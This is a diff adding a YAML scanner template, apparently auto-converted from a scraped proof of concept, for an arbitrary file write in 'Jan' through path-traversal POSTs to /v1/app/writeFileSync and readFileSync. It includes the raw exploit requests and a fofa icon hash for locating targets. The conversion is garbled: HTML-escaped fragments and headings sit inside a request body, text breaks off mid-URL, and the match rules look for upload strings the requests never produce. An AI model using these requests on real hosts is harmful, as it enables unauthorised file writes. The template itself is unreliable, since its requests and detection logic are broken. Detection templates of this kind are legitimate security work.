@@ -1,0 +1,159 @@
+Id:
+VulnIde: 'vuln-Tss-5283'
+Name: 'Jan任意文件上传漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/v1/app/readFileSync'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:124.0) Gecko/20100101 Firefox/124.0
+      Accept: */*
+      Referer: http://<IP>:<Port>
+      contentType: application/json
+      Content-Type: text/plain;charset=UTF-8
+    PostData: |-
+      ["file:/../../../../../tmp/a.txt","utf-8"]
+      %3C/pre%3E
+      %3Cp%3E%3Cimg src="https://github.com/wy876/POC/assets/139549762/0558b716-4096-4789-a8cb-2bcebab4a009" alt="image"%3E%3C/p%3E
+      %3Cp%3E%3Cimg src="https://github.com/wy876/POC/assets/139549762/a6bb5774-5e79-4b2a-86a7-e2a60b333fa9" alt="image"%3E%3C/p%3E
+      ## Jan任意文件上传漏洞
+      ## fofa
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+  - Method: POST
+    Url: '/v1/app/writeFileSync'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:124.0) Gecko/20100101 Firefox/124.0
+      Accept: */*
+      Referer: http://<IP>:<Port>
+      contentType: application/json
+      Content-Type: text/plain;charset=UTF-8
+    PostData: |-
+      ["/../../../../../tmp/a.txt","abc"]
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      upload success
+      上传成功
+      save path
+      文件上传成功
+      shell.jpg
+      /scripts/
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-434'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Jan任意文件上传漏洞
+  
+  【复现要点（语料节选）】
+  %3Ch2%3EJan任意文件上传漏洞%3C/h2%3E
+  %3Ch2%3Efofa%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Eicon_hash="-165268926"
+  %3C/pre%3E
+  %3Ch2%3Epoc%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /v1/app/writeFileSync HTTP/1.1
+  Host: {{Host}}
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:124.0) Gecko/20100101 Firefox/124.0
+  Accept: */*
+  Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+  Accept-Encoding: gzip, deflate, br
+  Referer: http://<IP>:<Port>
+  contentType: application/json
+  Content-Type: text/plain;charset=UTF-8
+  Content-Length: 35
+  Origin: http://<IP>:<Port>
+  Connection: close
+  ["/../../../../../tmp/a.txt","abc"]
+  POST /v1/app/readFileSync HTTP/1.1
+  Host: {{Host}}
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:124.0) Gecko/20100101 Firefox/124.0
+  Accept: */*
+  Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+  Accept-Encoding: gzip, deflate, br
+  Referer: http://<IP>:<Port>
+  contentType: application/json
+  Content-Type: text/plain;charset=UTF-8
+  Content-Length: 48
+  Origin: http://<IP>:<Port>
+  Connection: close
+  ["file:/../../../../../tmp/a.txt","utf-8"]
+  %3C/pre%3E
+  %3Cp%3E%3Cimg src="https://github.com/wy876/POC/assets/13954976
+  
+  【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+  【语料来源】xsssql（xsssql/aid-8731）
+Solution: |-
+  上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=108731
+  https://github.com/wy876/POC/assets/139549762/0558b716-4096-4789-a8cb-2bcebab4a009
+  https://github.com/wy876/POC/assets/139549762/a6bb5774-5e79-4b2a-86a7-e2a60b333fa9
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Jan任意文件上传漏洞
+    Description: |
+      【语料描述】Jan任意文件上传漏洞
+      
+      【复现要点（语料节选）】
+      %3Ch2%3EJan任意文件上传漏洞%3C/h2%3E
+      %3Ch2%3Efofa%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Eicon_hash="-165268926"
+      %3C/pre%3E
+      %3Ch2%3Epoc%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /v1/app/writeFileSync HTTP/1.1
+      Host: {{Host}}
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:124.0) Gecko/20100101 Firefox/124.0
+      Accept: */*
+      Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+      Accept-Encoding: gzip, deflate, br
+      Referer: http://<IP>:<Port>
+      contentType: application/json
+      Content-Type: text/plain;charset=UTF-8
+      Content-Length: 35
+      Origin: http://<IP>:<Port>
+      Connection: close
+      ["/../../../../../tmp/a.txt","abc"]
+      POST /v1/app/readFileSync HTTP/1.1
+      Host: {{Host}}
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:124.0) Gecko/20100101 Firefox/124.0
+      Accept: */*
+      Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+      Accept-Encoding: gzip, deflate, br
+      Referer: http://<IP>:<Port>
+      contentType: application/json
+      Content-Type: text/plain;charset=UTF-8
+      Content-Length: 48
+      Origin: http://<IP>:<Port>
+      Connection: close
+      ["file:/../../../../../tmp/a.txt","utf-8"]
+      %3C/pre%3E
+      %3Cp%3E%3Cimg src="https://github.com/wy876/POC/assets/13954976
+      
+      【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+      【语料来源】xsssql（xsssql/aid-8731）
+    Solution: |
+      上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Upload (xsssql aid-8731)
+    Description: |
+      [Corpus] Arbitrary File Upload in the component described by the article (aid-8731). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Rename and isolate uploaded files, validate type/content against an allowlist, and disable execution on upload directories.
+    AffectedProducts: ""
